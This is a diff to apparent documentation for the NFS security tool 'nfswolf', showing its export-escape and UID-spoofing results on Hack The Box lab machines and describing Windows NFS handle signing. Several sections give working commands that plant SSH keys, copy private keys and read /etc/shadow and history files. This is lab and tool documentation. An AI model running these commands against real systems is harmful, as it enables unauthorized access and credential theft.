@@ -17,8 +17,8 @@ On these boxes, nfswolf plants an SSH key or steals an existing private key thro
 The intended path requires exploiting a stack buffer overflow with shellcode to land a shell as `nobody`, then creating a local user and compiling a SUID binary on the NFS share to escalate to frank.
 
 ```
-nfswolf escape --privileged-port <target>
-nfswolf shell --privileged-port --nfs-version 3 -u 1000 -g 1000 --allow-write <target> --handle <escaped> -c 'put key.pub /home/frank/.ssh/authorized_keys'
+nfswolf escape <target>
+nfswolf shell --nfs-version 3 -u 1000 -g 1000 --allow-write <target> --handle <escaped> -c 'put key.pub /home/frank/.ssh/authorized_keys'
 ssh -i key frank@<target>
 ```
 
@@ -34,13 +34,13 @@ ssh -i key frank@<target>
 The intended path requires creating local users with matching UIDs, writing a PHP webshell to the NFS-mounted web root, catching a reverse shell, then stealing an X11 session cookie from a second NFS share and screenshotting the desktop to find the root password.
 
 ```
-nfswolf escape --privileged-port <target>
-nfswolf shell --privileged-port --nfs-version 3 -u 2017 -g 2017 --allow-write <target> --handle <escaped> -c 'mkdir /home/alex/.ssh'
-nfswolf shell --privileged-port --nfs-version 3 -u 2017 -g 2017 --allow-write <target> --handle <escaped> -c 'put key.pub /home/alex/.ssh/authorized_keys'
+nfswolf escape <target>
+nfswolf shell --nfs-version 3 -u 2017 -g 2017 --allow-write <target> --handle <escaped> -c 'mkdir /home/alex/.ssh'
+nfswolf shell --nfs-version 3 -u 2017 -g 2017 --allow-write <target> --handle <escaped> -c 'put key.pub /home/alex/.ssh/authorized_keys'
 ssh -i key alex@<target>
 ```
 
-FUSE mount also tested — the escaped handle was mounted with `nfswolf mount --privileged-port --nfs-version 3 --handle <escaped> <target> /mnt/squashed`. Shadow file, home directories and web root were accessible through the mount as ordinary files.
+FUSE mount also tested — the escaped handle was mounted with `nfswolf mount --nfs-version 3 --handle <escaped> <target> /mnt/squashed`. Shadow file, home directories and web root were accessible through the mount as ordinary files.
 
 | Result | |
 |--------|-|
@@ -54,8 +54,8 @@ FUSE mount also tested — the escaped handle was mounted with `nfswolf mount --
 The intended path requires exploiting a mass assignment vulnerability with newline injection for admin access, writing a PHP webshell through the admin export function, catching a reverse shell, then abusing a SetUID binary with directory traversal to read jack's SSH key.
 
 ```
-nfswolf escape --privileged-port <target>
-nfswolf shell --privileged-port --nfs-version 3 -u 1000 -g 1000 <target> --handle <escaped> -c 'get /home/jack/.ssh/id_rsa /tmp/jack_key'
+nfswolf escape <target>
+nfswolf shell --nfs-version 3 -u 1000 -g 1000 <target> --handle <escaped> -c 'get /home/jack/.ssh/id_rsa /tmp/jack_key'
 ssh -i /tmp/jack_key jack@<target>
 ```
 
@@ -80,9 +80,9 @@ The intended path uses netexec to break out of exports, reads `/etc/shadow` and 
 nfswolf replaces the first half of that chain — the escape and credential extraction — in three commands:
 
 ```
-nfswolf escape --privileged-port <target>
-nfswolf shell --privileged-port --nfs-version 3 -u 0 -g 42 --aux-gids 42 <target> --handle <escaped> -c 'cat /etc/shadow'
-nfswolf shell --privileged-port --nfs-version 3 -u 1337 -g 1337 <target> --handle <escaped> -c 'cat /home/service/.psql_history'
+nfswolf escape <target>
+nfswolf shell --nfs-version 3 -u 0 -g 42 --aux-gids 42 <target> --handle <escaped> -c 'cat /etc/shadow'
+nfswolf shell --nfs-version 3 -u 1337 -g 1337 <target> --handle <escaped> -c 'cat /home/service/.psql_history'
 ```
 
 The PostgreSQL tunnel chain is still needed for shell access:
@@ -112,9 +112,9 @@ The intended path mounts the NFS share to find an onboarding PDF with webmail cr
 nfswolf extracts every credential that chain discovers — and more — in four commands:
 
 ```
-nfswolf escape --privileged-port <target>
-nfswolf shell --privileged-port --nfs-version 3 -u 0 -g 0 <target> --handle <escaped> -c 'get /srv/nfs/onboarding/New_Employee_Access.pdf /tmp/onboarding.pdf'
-nfswolf shell --privileged-port --nfs-version 3 -u 0 -g 42 --aux-gids 42 <target> --handle <escaped> -c 'cat /etc/shadow'
+nfswolf escape <target>
+nfswolf shell --nfs-version 3 -u 0 -g 0 <target> --handle <escaped> -c 'get /srv/nfs/onboarding/New_Employee_Access.pdf /tmp/onboarding.pdf'
+nfswolf shell --nfs-version 3 -u 0 -g 42 --aux-gids 42 <target> --handle <escaped> -c 'cat /etc/shadow'
 john --wordlist=<(echo 'Enigma2024!') shadow.txt
 ```
 
@@ -132,15 +132,17 @@ The analyzer detected AUTH_TLS support (F-3.8, RFC 9289) on this box — the fir
 
 ---
 
-## Windows NFS: no escape, full data access
+## Windows NFS: HMAC-signed handles, universal anonymous access
 
-Windows NFS Server uses opaque, server-generated file handles that cannot be forged. Export escape does not apply — nfswolf correctly reports "no new handles found" on every Windows box. However, the exports themselves are misconfigured: all are world-accessible (`*`), all accept AUTH_SYS, and all enable NFSv2 alongside NFSv3/v4, allowing version downgrade (F-1.6). UID spoofing against AUTH_SYS still works.
+Windows NFS Server (Services for NFS / nfssvr.sys) uses 32-byte file handles containing an NTFS file reference number, the export root reference, a 6-byte volume identifier and a 10-byte HMAC signature. `nfswolf decode` now fully decodes this format. Handle signing is enabled by default and was enabled on every box tested (HTB and lab) — the HMAC is computed per-handle over the identification bytes, and modifying any field produces "Garbage arguments" (`NFS3ERR_BADHANDLE`). Export escape does not apply.
+
+However, the Windows NFS authentication model has a different weakness: **all AUTH_SYS UIDs map to a single anonymous identity** (uid/gid 4294967294). UID spoofing has no effect because every UID gets the same access. Every file within each export is accessible to any network client regardless of claimed credentials. All tested exports are world-accessible (`*`), all accept AUTH_SYS, and all enable NFSv2 alongside NFSv3/v4, allowing version downgrade (F-1.6). Parent directory traversal (`..`) is pinned to the export root — Windows NFS enforces subtree isolation at the server level, blocking LOOKUPP escape.
 
 ### Remote — Easy (Windows Server)
 
 ```
 nfswolf scan <target>
-nfswolf shell --privileged-port --nfs-version 3 <target>:/site_backups -c 'll'
+nfswolf shell --nfs-version 3 <target>:/site_backups -c 'll'
 ```
 
 The export contains a full Umbraco CMS site backup. The intended path requires finding admin credentials in an SDF database file, cracking the SHA-1 hash, then abusing the Umbraco admin panel for RCE. nfswolf reads `Umbraco.sdf` directly from the NFS share.
@@ -149,7 +151,8 @@ NFSv4 fails on this box with `NFS4ERR_MINOR_VERS_MISMATCH` — Windows NFS requi
 
 | Result | |
 |--------|-|
-| Export escape | Not possible (Windows opaque handles) |
+| Export escape | Not possible (HMAC signing enabled, per-handle validation) |
+| Handle decode | MFT#89954 seq=5, vol=438098825002, HMAC=ee3c40dd5c... |
 | Data access | Full `Umbraco.sdf` database with admin hash readable |
 | Findings | 8 total: 4 high (F-1.6, F-7.1, F-1.1, F-3.4), 1 medium, 3 low/info (F-5.7 case-insensitive) |
 
@@ -157,14 +160,14 @@ NFSv4 fails on this box with `NFS4ERR_MINOR_VERS_MISMATCH` — Windows NFS requi
 
 ```
 nfswolf scan <target>
-nfswolf shell --privileged-port --nfs-version 3 <target>:/MirageReports -c 'll'
+nfswolf shell --nfs-version 3 <target>:/MirageReports -c 'll'
 ```
 
 An Active Directory domain controller with an NFS export containing pentest report PDFs. The export is world-writable (F-4.4), allowing symlink planting.
 
 | Result | |
 |--------|-|
-| Export escape | Not possible (Windows opaque handles) |
+| Export escape | Not possible (HMAC signing enabled) |
 | Data access | Pentest report PDFs readable |
 | Findings | 9 total: 5 high (F-1.6, F-7.1, F-1.1, F-3.4, F-4.4), 1 medium, 3 low/info |
 
@@ -172,14 +175,14 @@ An Active Directory domain controller with an NFS export containing pentest repo
 
 ```
 nfswolf scan <target>
-nfswolf shell --privileged-port --nfs-version 3 <target>:/helpdesk -c 'll'
+nfswolf shell --nfs-version 3 <target>:/helpdesk -c 'll'
 ```
 
 Another AD DC. The export advertises Kerberos (`krb5`, `krb5i`, `krb5p`) alongside AUTH_SYS, triggering the mixed-auth finding F-1.7. AUTH_SYS still works, so the Kerberos protection is bypassable. The share contains PFX certificates and private keys.
 
 | Result | |
 |--------|-|
-| Export escape | Not possible (Windows opaque handles) |
+| Export escape | Not possible (HMAC signing enabled) |
 | Data access | Certificates: `baker.crt`, `baker.key`, `clark.pfx`, `lewis.pfx`, `scott.pfx` |
 | Findings | 7 total: 4 high (F-1.6, F-7.1, F-1.7, F-3.4), 1 medium, 2 low/info (F-5.7) |
 
@@ -187,15 +190,15 @@ Another AD DC. The export advertises Kerberos (`krb5`, `krb5i`, `krb5p`) alongsi
 
 ```
 nfswolf scan <target>
-nfswolf analyze --privileged-port <target>
-nfswolf shell --privileged-port --nfs-version 3 <target>:/profiles -c 'll'
+nfswolf analyze <target>
+nfswolf shell --nfs-version 3 <target>:/profiles -c 'll'
 ```
 
 An AD DC with an NFS-exported user profile directory. Twelve subdirectories are world-writable (F-4.4), exposing AD user profile data to any host on the network. This box had the highest finding count of any tested machine.
 
 | Result | |
 |--------|-|
-| Export escape | Not possible (Windows opaque handles) |
+| Export escape | Not possible (HMAC signing enabled) |
 | Data access | AD user profile directories (AppData, Desktop, Documents, etc.) |
 | Findings | 20 total: 16 high (12 × F-4.4 world-writable dirs), 1 medium, 3 low/info |
 
@@ -219,7 +222,7 @@ Four boxes have NFS services that are not externally accessible. NFS is part of 
 | | Linux writable | Linux read-only | Windows |
 |-|----------------|-----------------|---------|
 | **Boxes** | Jail, Squashed, Clicker | Enigma (Slonik behind firewall) | Remote, Mirage, Scepter, VulnCicada |
-| **Export escape** | 3/3 | 1/1 (+ Slonik prior) | 0/4 (Windows handles not forgeable) |
+| **Export escape** | 3/3 | 1/1 (+ Slonik prior) | 0/4 (HMAC signing blocks forgery) |
 | **Shell via NFS** | 3/3 | 0/1 (credentials extracted) | N/A |
 | **`/etc/shadow`** | 2/3 | 1/1 (+ Slonik prior) | N/A |
 | **Sensitive data** | 3/3 | 1/1 | 4/4 |
@@ -228,4 +231,8 @@ Subcommands tested across all eight externally accessible machines: `scan`, `esc
 
 !!! info "Limitations"
 
-    `root_squash` blocked root-level writes on every Linux box — no box was rootable through NFS alone. All Linux boxes accepted connections from unprivileged source ports (none enforced the `secure` export option), so `--privileged-port` is not required. UID spoofing (F-1.1) depends on [AUTH_SYS](../nfs/authentication.md), which Kerberos-only exports would prevent — though Scepter showed that mixed Kerberos + AUTH_SYS still allows AUTH_SYS access (F-1.7). Windows NFS handles are opaque and cannot be forged, but AUTH_SYS credential spoofing still grants access to any file the export permissions allow.
+    `root_squash` blocked root-level writes on every Linux box — no box was rootable through NFS alone. All Linux boxes accepted connections from unprivileged source ports (none enforced the `secure` export option), so `--privileged-port` is not required. UID spoofing (F-1.1) depends on [AUTH_SYS](../nfs/authentication.md), which Kerberos-only exports would prevent — though Scepter showed that mixed Kerberos + AUTH_SYS still allows AUTH_SYS access (F-1.7).
+
+!!! info "Windows NFS handle format"
+
+    Windows NFS handles are 32 bytes (NFSv3) or 28 bytes (NFSv4.1). The NFSv3 format contains an NTFS file reference number (MFT record + sequence), the export root reference, a 6-byte volume identifier and a 10-byte HMAC signature. Handle signing is enabled by default and was enabled on every box tested — forging a handle with a modified MFT record or a zeroed/reused HMAC returns `NFS3ERR_BADHANDLE`. Parent traversal (`cd ..`) is pinned to the export root. `nfswolf decode` now fully decodes both Windows handle formats and reports signing status. UID spoofing is irrelevant: Windows NFS maps all AUTH_SYS UIDs to a single anonymous identity (uid/gid 4294967294), so every network client gets the same access regardless of claimed credentials.
